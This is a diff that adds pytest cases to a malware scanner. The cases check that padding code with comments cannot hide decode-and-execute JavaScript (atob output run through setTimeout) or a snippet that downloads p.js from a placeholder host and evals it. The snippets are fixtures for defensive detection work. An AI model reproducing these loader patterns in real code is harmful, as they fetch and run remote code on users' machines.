@@ -215,6 +215,28 @@ def test_decode_in_place_reaches_sink_fires(tmp_path, body):
     _fires(tmp_path, {"stage.js": _PLACE + body}, DECODE_EXEC)
 
 
+@pytest.mark.parametrize("comments", [1, 4, 5, 40, 400])
+@pytest.mark.parametrize("body", [
+    "let stage;\nstage GAP = atob(payload);\nsetTimeout(stage, 0);\n",
+    "let stage;\n(stage GAP) = atob(payload);\nsetTimeout(stage, 0);\n",
+    "let stage;\n[stage] GAP = [atob(payload)];\nsetTimeout(stage, 0);\n",
+])
+def test_no_number_of_comments_hides_an_assignment(tmp_path, body, comments):
+    body = body.replace("GAP", "/* x */ " * comments)
+    _fires(tmp_path, {"stage.js": _PLACE + body}, DECODE_EXEC)
+
+
+@pytest.mark.parametrize("comments", [0, 4, 5, 400])
+def test_no_number_of_comments_hides_a_downloaded_body(tmp_path, comments):
+    source = (
+        'const https = require("https");\n'
+        'https.get("https://h.example.invalid/p.js", (res) => {\n  const parts = [];\n'
+        '  res.on("data", (c) => parts.push(c));\n  res.on("end", () => {\n    let body;\n'
+        '    body GAP = Buffer.concat(parts).toString();\n    eval(body);\n  });\n});\n'
+    )
+    _fires(tmp_path, {"a.js": source.replace("GAP", "/* x */ " * comments)}, FETCH_EXEC)
+
+
 # --- Benign twins: timers, global objects, `with`, `catch` and patterns with no decoded code ---
 @pytest.mark.parametrize(
     "body",
